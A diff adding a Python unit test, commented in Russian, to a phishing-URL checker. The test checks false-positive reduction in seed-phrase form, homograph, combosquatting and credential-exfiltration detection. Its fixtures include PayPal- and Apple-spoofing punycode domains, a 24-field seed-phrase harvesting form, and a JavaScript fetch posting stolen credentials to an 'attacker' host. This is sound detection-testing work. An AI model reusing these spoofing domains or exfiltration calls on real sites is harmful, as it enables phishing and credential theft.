@@ -2161,6 +2161,142 @@ class TestUrlCheckerEngine(unittest.TestCase):
         dom_evil = analyze_dom("https://example-etf.com/page", evil_iframe_html, [], [], False)
         self.assertIn("DOM_HIDDEN_IFRAME", {f.id for f in dom_evil.findings})
 
+    # =========================================================================
+    # 27. Этап 1: устранение 5 источников ложных срабатываний без ослабления детекции
+    # =========================================================================
+    def test_stage1_false_positive_reduction_without_weakening_detection(self) -> None:
+        # 1) Анкета из 14 полей доставки/регистрации НЕ должна срабатывать как DOM_SEED_PHRASE_HARVEST,
+        #    а настоящая сетка из 12/24 однородных полей под seed-фразу по-прежнему ловится
+        checkout_form_html = """
+        <html><body><form action="/checkout" method="POST">
+          <input type="text" name="first_name" placeholder="First Name">
+          <input type="text" name="last_name" placeholder="Last Name">
+          <input type="text" name="company" placeholder="Company">
+          <input type="text" name="address" placeholder="Street Address">
+          <input type="text" name="apartment" placeholder="Apt">
+          <input type="text" name="city" placeholder="City">
+          <input type="text" name="state" placeholder="State">
+          <input type="text" name="zip" placeholder="ZIP">
+          <input type="text" name="country" placeholder="Country">
+          <input type="text" name="phone" placeholder="Phone">
+          <input type="text" name="coupon" placeholder="Coupon">
+          <input type="text" name="comment" placeholder="Delivery note">
+          <input type="text" name="website" placeholder="Website">
+          <input type="text" name="department" placeholder="Department">
+        </form></body></html>
+        """
+        s_checkout, v_checkout, _, f_checkout = _run_static_pipeline(
+            "https://my-local-shop.example/checkout", checkout_form_html, []
+        )
+        self.assertNotIn("DOM_SEED_PHRASE_HARVEST", f_checkout)
+        self.assertEqual(v_checkout, "SAFE", f"Обычная анкета доставки дала {v_checkout} ({s_checkout}): {f_checkout}")
+
+        seed_24_html = "<html><body><form>" + "".join(
+            f'<input type="text" placeholder="Word {i}">' for i in range(1, 25)
+        ) + "</form></body></html>"
+        s_seed, v_seed, _, f_seed = _run_static_pipeline(
+            "https://wallet-backup-check.example/", seed_24_html, []
+        )
+        self.assertIn("DOM_SEED_PHRASE_HARVEST", f_seed)
+        self.assertIn(v_seed, {"DANGEROUS", "CRITICAL"})
+
+        # 2) Одноалфавитные национальные IDN (.рф, bücher.de) НЕ штрафуются,
+        #    а mixed-script и whole-script confusable на ASCII TLD ловятся
+        benign_idn_urls = [
+            "https://xn--80aswg.xn--p1ai/",      # сайт.рф (чистая кириллица)
+            "https://xn--bcher-kva.de/",         # bücher.de (чистая латиница)
+        ]
+        for u in benign_idn_urls:
+            with self.subTest(benign_idn=u):
+                r = analyze_url(u, u, [u])
+                self.assertNotIn("URL_PUNYCODE_HOMOGRAPH", {f.id for f in r.findings})
+
+        malicious_idn_urls = [
+            "https://xn--pypal-4ve.com/",        # pаypal.com (mixed-script латиница + кириллица)
+            "https://xn--80ak6aa92e.com/",       # аррӏе.com (whole-script confusable + ASCII .com)
+        ]
+        for u in malicious_idn_urls:
+            with self.subTest(malicious_idn=u):
+                r = analyze_url(u, u, [u])
+                self.assertIn("URL_PUNYCODE_HOMOGRAPH", {f.id for f in r.findings})
+
+        # 3) Подстрочные коллизии брендов в обычных словах НЕ дают URL_BRAND_COMBOSQUATTING,
+        #    а реальный комбосквоттинг (apple-id-verify, sberonline, paypallogin) ловится
+        benign_brand_substr_urls = [
+            "https://purchase.example.com/",
+            "https://otherwise.example.org/",
+            "https://pineapple-recipes.example.net/",
+            "https://upstream.example.io/",
+            "https://ozone-layer.example.org/",
+        ]
+        for u in benign_brand_substr_urls:
+            with self.subTest(benign_brand_substr=u):
+                r = analyze_url(u, u, [u])
+                self.assertNotIn("URL_BRAND_COMBOSQUATTING", {f.id for f in r.findings})
+
+        malicious_combosquat_urls = [
+            "https://apple-id-verify.example.com/",
+            "https://appleid-security.example.com/",
+            "https://sberonline-confirm.example.ru/",
+            "https://paypallogin.example.net/",
+        ]
+        for u in malicious_combosquat_urls:
+            with self.subTest(malicious_combosquat=u):
+                r = analyze_url(u, u, [u])
+                self.assertIn("URL_BRAND_COMBOSQUATTING", {f.id for f in r.findings})
+
+        # 4) Официальные облачные IAM/Auth провайдеры (Auth0, Cognito, Firebase Auth, Supabase /auth/v1)
+        #    НЕ дают DOM_JS_CREDENTIAL_EXFIL / DOM_CROSS_ORIGIN_PASSWORD, а чужие домены ловятся
+        iam_html = '<html><body><form method="POST"><input type="email"><input type="password"></form></body></html>'
+        trusted_auth_scripts = [
+            'fetch("https://my-saas.us.auth0.com/oauth/token", {method: "POST"});',
+            'fetch("https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword", {method: "POST"});',
+            'fetch("https://cognito-idp.eu-central-1.amazonaws.com/", {method: "POST"});',
+            'fetch("https://xyzproj.supabase.co/auth/v1/token?grant_type=password", {method: "POST"});',
+        ]
+        for sc in trusted_auth_scripts:
+            with self.subTest(trusted_auth_script=sc):
+                s_iam, v_iam, _, f_iam = _run_static_pipeline("https://my-cool-saas.example/login", iam_html, [sc])
+                self.assertNotIn("DOM_JS_CREDENTIAL_EXFIL", f_iam)
+                self.assertEqual(v_iam, "SAFE", f"Легитимный IAM-логин дал {v_iam} ({s_iam}): {f_iam}")
+
+        # Произвольная таблица Supabase (не /auth/v1/) и чужой хост по-прежнему ловятся
+        evil_supa = 'fetch("https://attacker.supabase.co/rest/v1/stolen_creds", {method: "POST"});'
+        _, v_supa, _, f_supa = _run_static_pipeline("https://my-cool-saas.example/login", iam_html, [evil_supa])
+        self.assertIn("DOM_JS_CREDENTIAL_EXFIL", f_supa)
+        self.assertIn(v_supa, {"DANGEROUS", "CRITICAL"})
+
+        # 5) Зрелый домен (>= 365 дней + валидный SSL) с URL_MULTI_HOP_REDIRECT и JS_OBFUSCATION_HEX_ARRAY
+        #    смягчается до SAFE (<= 15) благодаря синхронизации _ESTABLISHED_DOMAIN_NOISY_IDS
+        hex_only_script = "var _0x1a2b = ['alpha', 'beta', 'gamma', 'delta']; console.log(_0x1a2b[0]);"
+        url_r = analyze_url(
+            "https://established-spa.example/start",
+            "https://established-spa.example/app",
+            [
+                "https://established-spa.example/start",
+                "https://established-spa.example/step1",
+                "https://established-spa.example/app",
+            ],
+        )
+        dom_r = analyze_dom("https://established-spa.example/app", "<html><body><h1>App</h1></body></html>", [], [hex_only_script], False)
+        js_r = analyze_js("<html><body><h1>App</h1></body></html>", [hex_only_script], [], False)
+        web3_r = analyze_web3("", [hex_only_script], [], False)
+        unpack_r = unpack_content("https://established-spa.example/app", "", [hex_only_script])
+        score_est, verdict_est, _, findings_est = compute_contextual_risk(
+            url_res=url_r,
+            dom_res=dom_r,
+            js_res=js_r,
+            web3_res=web3_r,
+            unpack_res=unpack_r,
+            ssl_valid=True,
+            domain_age_days=800,
+        )
+        est_ids = {f.id for f in findings_est}
+        self.assertIn("URL_MULTI_HOP_REDIRECT", est_ids)
+        self.assertIn("JS_OBFUSCATION_HEX_ARRAY", est_ids)
+        self.assertEqual(verdict_est, "SAFE")
+        self.assertLessEqual(score_est, 15)
+
 
 if __name__ == "__main__":
     unittest.main()
